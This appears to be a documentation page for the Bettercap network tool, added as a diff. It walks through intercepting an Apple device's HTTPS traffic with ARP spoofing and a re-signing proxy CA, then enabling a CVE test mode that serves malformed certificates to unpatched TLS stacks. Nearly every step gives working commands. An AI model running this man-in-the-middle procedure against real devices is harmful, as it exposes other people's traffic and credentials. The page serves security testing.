@@ -1,0 +1,182 @@
+---
+title: "How to MITM Apple Devices with TLS"
+description: "Intercept an Apple device with Bettercap ARP spoofing and its CA, then test the documented CVE-2026-114015 certificate mode against unpatched TLS stacks."
+sidebar:
+  hidden: true
+howto:
+  category: network
+  kind: procedure
+  modules: [https.proxy, arp.spoof]
+  difficulty: advanced
+  time: "25 min"
+  duration: PT25M
+  requirements:
+    - Bettercap with HTTPS proxy support for the certificate mode in use
+    - Layer 2 access to the Apple device and its IPv4 gateway
+    - Ability to install and trust the proxy CA on the Apple device
+    - Root privileges for ARP spoofing and port redirection
+  reference: "HTTPS proxy docs, post-2.43.0"
+  order: 40
+  steps:
+    - name: Step 1 — Locate the Apple device and gateway
+      text: Start Bettercap on the LAN interface, enable discovery and list hosts with net.show to identify the Apple device and gateway addresses.
+    - name: Step 2 — Prepare the HTTPS proxy CA
+      text: Set the CA certificate and key paths, start the HTTPS proxy so the CA files exist, and confirm the listener ports before routing traffic.
+    - name: Step 3 — Install and trust the CA on the Apple device
+      text: Transfer the CA certificate to the Apple device and install it as a trusted root so normal CA-signed interception validates.
+    - name: Step 4 — Route the device and start the proxy
+      text: Target the Apple device with arp.spoof, enable full-duplex spoofing and start the spoofer so its HTTPS connections reach the running proxy.
+    - name: Step 5 — Capture normal TLS sessions
+      text: Browse from the Apple device and read the event stream to confirm CA-signed TLS sessions complete without certificate warnings.
+    - name: Step 6 — Enable the CVE-2026-114015 test mode
+      text: Set https.proxy.cve_2026_114015 true, restart the HTTPS proxy and observe whether the device accepts the malformed leaf followed by the origin chain.
+    - name: Step 7 — Interpret results and clean up
+      text: Compare accepted and rejected handshakes, disable the certificate mode, stop ARP spoofing and the proxy, and remove the CA profile.
+---
+
+Apple devices validate TLS against their system trust store, so Bettercap's standard HTTPS path requires the device to trust the proxy CA before a re-signed leaf certificate is accepted. Once trusted, `https.proxy` fetches the original certificate from the destination and re-signs the chain on the fly while `arp.spoof` keeps the device's traffic on the Bettercap host.
+
+The HTTPS proxy documentation also covers a post-2.43.0 mode controlled by `https.proxy.cve_2026_114015`. Instead of signing a leaf with the proxy CA, it serves a malformed leaf certificate followed by the real origin certificate chain. Only unpatched Apple TLS stacks that silently skip unparseable certificates accept it; patched Apple releases and strict TLS clients reject the handshake, and the mode ignores CA settings.
+
+:::caution[Post-2.43.0 feature]
+`https.proxy.cve_2026_114015` is documented after Bettercap 2.43.0. Confirm the installed release supports the parameter before planning around it. It requires the HTTPS proxy and an ARP man-in-the-middle path, and it only affects unpatched Apple TLS stacks.
+:::
+
+You need the Apple device on the same IPv4 Layer 2 segment, root privileges and, for normal CA interception, the ability to install the CA on the device. Certificate pinning and Certificate Transparency enforcement still reject a re-signed chain, apps that do not use the system trust store keep their own validation, and `arp.spoof` does not cover IPv6 traffic.
+
+## Step 1 — Locate the Apple device and gateway
+
+Start Bettercap on the LAN interface and enable passive and active discovery so the host list includes the Apple device and gateway. The host table gives the IP and MAC addresses needed for the ARP target configuration.
+
+**Shell**
+```bash
+sudo bettercap -iface eth0
+```
+
+**Bettercap session**
+```text
+net.recon on
+net.probe on
+net.show
+```
+
+**Checkpoint:** the Apple device and gateway appear in `net.show` with their addresses. Record the device IP and gateway address before continuing.
+
+## Step 2 — Prepare the HTTPS proxy CA
+
+Set the CA certificate and key paths, then enable the HTTPS proxy so the CA files exist and the listener is ready. The default certificate is `~/.bettercap-ca.cert.pem`, the key is `~/.bettercap-ca.key.pem`, and the proxy listens on `https.proxy.port` `8083` while redirecting `https.port` `443`.
+
+**Bettercap session**
+```text
+set https.proxy.certificate ~/.bettercap-ca.cert.pem
+set https.proxy.key ~/.bettercap-ca.key.pem
+set https.port 443
+set https.proxy.port 8083
+https.proxy on
+```
+
+**Checkpoint:** the HTTPS proxy starts and the CA certificate file exists at the configured path. No device traffic is redirected yet because ARP spoofing is still off.
+
+## Step 3 — Install and trust the CA on the Apple device
+
+Transfer the CA certificate to the Apple device and install it as a trusted root. On macOS, copy the file and add it to the trust store; on iOS, deliver the certificate through a file-sharing channel such as email or AirDrop, install the profile and explicitly enable full trust for TLS. Keep the key file on the Bettercap host only.
+
+**Shell**
+```bash
+openssl x509 -in ~/.bettercap-ca.cert.pem -noout -subject -issuer
+scp ~/.bettercap-ca.cert.pem user@192.168.1.23:/tmp/bettercap-ca.cert.pem
+```
+
+**Checkpoint:** the Apple device shows the CA as installed and trusted for TLS. If the device only saves the file without installing the profile or enabling trust, normal interception will still produce warnings.
+
+## Step 4 — Route the device and start the proxy
+
+Point `arp.spoof.targets` at the Apple device and enable full-duplex spoofing so return traffic also crosses Bettercap. The HTTPS proxy is already listening, so starting the spoofer redirects the device's TLS connections to it.
+
+**Bettercap session**
+```text
+set arp.spoof.targets 192.168.1.23
+set arp.spoof.fullduplex true
+set arp.spoof.internal false
+arp.spoof on
+```
+
+**Checkpoint:** events report `arp.spoof` starting and the Apple device keeps working through the gateway. If connectivity drops, check `arp.spoof.forwarding` and full-duplex mode.
+
+## Step 5 — Capture normal TLS sessions
+
+Browse from the Apple device to an HTTPS site and read the event stream for completed sessions. A successful normal interception shows the certificate issuer as the Bettercap CA and exposes request details to the proxy.
+
+**Bettercap session**
+```text
+events.show 50
+```
+
+**Checkpoint:** the device loads HTTPS pages without a certificate warning and the event stream records the requests. A warning or failed handshake means the CA is not trusted or the app rejects the re-signed chain.
+
+## Step 6 — Enable the CVE-2026-114015 test mode
+
+Set `https.proxy.cve_2026_114015 true` and restart the HTTPS proxy so the new behavior applies. In this mode the proxy serves a malformed leaf certificate followed by the real origin chain instead of a CA-signed leaf, ignoring the CA settings.
+
+**Bettercap session**
+```text
+set https.proxy.cve_2026_114015 true
+https.proxy off
+https.proxy on
+events.show 50
+```
+
+**Checkpoint:** open an HTTPS site from the Apple device. If the handshake completes and the proxy records requests, the device accepted the malformed leaf; a TLS error or rejected connection shows a patched or strict stack.
+
+## Step 7 — Interpret results and clean up
+
+Disable the certificate mode, stop ARP spoofing and the proxy, and remove the CA profile from the device if it is no longer needed. Compare the result with the normal CA mode: a device that rejects the flag but accepts the trusted CA is patched against this behavior, while rejection in both modes points to pinning or missing trust.
+
+**Bettercap session**
+```text
+set https.proxy.cve_2026_114015 false
+arp.spoof off
+https.proxy off
+net.probe off
+net.recon off
+```
+
+**Checkpoint:** events report the modules stopping and the device reaches the gateway directly again. Re-test a patched device in normal CA mode only if the CA remains installed.
+
+## Decision and limits
+
+| Mode or condition | Observed behavior | Limit |
+| --- | --- | --- |
+| CA-signed leaf, CA trusted | Device validates and proxy sees requests | Apps with pinning or their own trust store still reject |
+| CA-signed leaf, CA untrusted | Certificate warning or failed handshake | CA must be installed and trusted for TLS |
+| `https.proxy.cve_2026_114015 true`, unpatched Apple stack | Malformed leaf plus origin chain accepted | Works only against unpatched Apple TLS stacks |
+| `https.proxy.cve_2026_114015 true`, patched or strict client | Handshake rejected | Patched Apple releases and strict TLS clients fail |
+| Flag enabled | CA settings ignored | Requires HTTPS proxy on and ARP man-in-the-middle path |
+| IPv6 traffic | Not redirected by `arp.spoof` | Needs a separate IPv6 spoofing path |
+
+## Troubleshooting
+
+| Symptom | Cause | Fix |
+| --- | --- | --- |
+| Normal mode shows a certificate warning | CA profile not installed or trust not enabled | Install the CA on the device and enable full trust for TLS |
+| Normal mode works in Safari but one app fails | App uses pinning or its own trust store | Use a client without pinning; CA installation is not enough |
+| CVE mode handshake rejected | Device runtime is patched or the TLS client is strict | Confirm the device version; test only against an unpatched stack |
+| CVE mode has no effect | Parameter not supported by the installed release or proxy not restarted | Check the installed release and restart `https.proxy` after setting the flag |
+| Apple device bypasses the proxy | Device not targeted or IPv6 path is used | Verify `arp.spoof.targets`, full-duplex and forwarding; check IPv4 path |
+| Device loses connectivity after enabling spoofing | Forwarding disabled or full-duplex misconfigured | Keep `arp.spoof.forwarding true` and `arp.spoof.fullduplex true` |
+| Device keeps warning after cleanup | CA profile still installed or cache stale | Remove the CA profile and restart the device connection |
+
+## Related guides
+
+- [How to Intercept HTTPS Traffic](/how-to/network/intercept-https/)
+- [How to MITM a LAN with ARP Spoofing](/how-to/network/arp-spoofing-mitm/)
+- [How to Hack DNS with Spoofing](/how-to/network/dns-spoofing/)
+- [All network how-tos](/how-to/network/)
+
+## Reference
+
+- [HTTPS proxy module](/modules/ethernet/proxies/httpsproxy/)
+- [HTTP proxy module](/modules/ethernet/proxies/httpproxy/)
+- [ARP spoofing module](/modules/ethernet/spoofers/arpspoof/)
+- [Session events](/modules/core/eventsstream/)
+- HTTPS proxy docs, post-2.43.0
